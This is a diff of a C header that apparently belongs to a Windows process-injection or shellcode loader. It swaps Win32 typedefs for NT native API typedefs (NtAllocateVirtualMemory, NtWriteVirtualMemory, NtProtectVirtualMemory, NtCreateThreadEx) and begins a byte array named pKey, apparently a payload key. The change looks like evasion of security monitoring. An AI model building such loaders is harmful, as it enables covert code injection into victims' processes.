@@ -1,26 +1,67 @@
 #pragma once
-typedef LPVOID(WINAPI* myVirtualAllocEx)(
-    HANDLE hProcess,
-    LPVOID lpAddress,
-    SIZE_T dwSize,
-    DWORD flAllocationType,
-    DWORD flProtect
+typedef const OBJECT_ATTRIBUTES* PCOBJECT_ATTRIBUTES;
+#ifndef PCLIENT_ID
+typedef CLIENT_ID* PCLIENT_ID;
+#endif
+
+typedef NTSTATUS(NTAPI* fnOpenProcess)(
+    _Out_ PHANDLE ProcessHandle,
+    _In_ ACCESS_MASK DesiredAccess,
+    _In_ PCOBJECT_ATTRIBUTES ObjectAttributes,
+    _In_opt_ PCLIENT_ID ClientId
     );
-typedef BOOL(WINAPI* myVirtualProtectEx)(
-    HANDLE hProcess,
-    LPVOID lpAddress,
-    SIZE_T dwSize,
-    DWORD  flNewProtect,
-    PDWORD lpflOldProtect
-    );
-typedef HANDLE(WINAPI* myCreateThread)(
-    LPSECURITY_ATTRIBUTES lpThreadAttributes,
-    SIZE_T dwStackSize,
-    LPTHREAD_START_ROUTINE lpStartAddress,
-    LPVOID lpParameter,
-    DWORD dwCreationFlags,
-    LPDWORD lpThreadId
-    );
+
+typedef NTSTATUS(NTAPI* fnNtWriteVirtualMemory)(
+    IN HANDLE ProcessHandle,
+    IN PVOID BaseAddress,
+    IN PVOID Buffer,
+    IN SIZE_T NumberOfBytesToWrite,
+    OUT PSIZE_T NumberOfBytesWritten OPTIONAL);
+
+typedef NTSTATUS(NTAPI* fnNtAllocateVirtualMemory)(
+    IN HANDLE ProcessHandle,
+    IN OUT PVOID* BaseAddress,
+    IN ULONG ZeroBits,
+    IN OUT PSIZE_T RegionSize,
+    IN ULONG AllocationType,
+    IN ULONG Protect);
+
+typedef NTSTATUS(NTAPI* fnNtProtectVirtualMemory)(
+    IN HANDLE ProcessHandle,
+    IN OUT PVOID* BaseAddress,
+    IN OUT PSIZE_T RegionSize,
+    IN ULONG NewProtect,
+    OUT PULONG OldProtect);
+
+typedef struct _PS_ATTRIBUTE
+{
+    ULONG  Attribute;
+    SIZE_T Size;
+    union
+    {
+        ULONG Value;
+        PVOID ValuePtr;
+    } u1;
+    PSIZE_T ReturnLength;
+} PS_ATTRIBUTE, * PPS_ATTRIBUTE;
+typedef struct _PS_ATTRIBUTE_LIST
+{
+    SIZE_T       TotalLength;
+    PS_ATTRIBUTE Attributes[1];
+} PS_ATTRIBUTE_LIST, * PPS_ATTRIBUTE_LIST;
+
+typedef NTSTATUS(NTAPI* fnNtCreateThreadEx)(
+    OUT PHANDLE ThreadHandle,
+    IN ACCESS_MASK DesiredAccess,
+    IN POBJECT_ATTRIBUTES ObjectAttributes OPTIONAL,
+    IN HANDLE ProcessHandle,
+    IN PVOID StartRoutine,
+    IN PVOID Argument OPTIONAL,
+    IN ULONG CreateFlags,
+    IN SIZE_T ZeroBits,
+    IN SIZE_T StackSize,
+    IN SIZE_T MaximumStackSize,
+    IN PPS_ATTRIBUTE_LIST AttributeList OPTIONAL);
 
 unsigned char pKey[] = {
         0xB8, 0x71, 0xFA, 0x30, 0x51, 0x13, 0x0C, 0x52, 0x25, 0x2E, 0x38, 0x95, 0x40, 0x6B, 0x14, 0x8C,
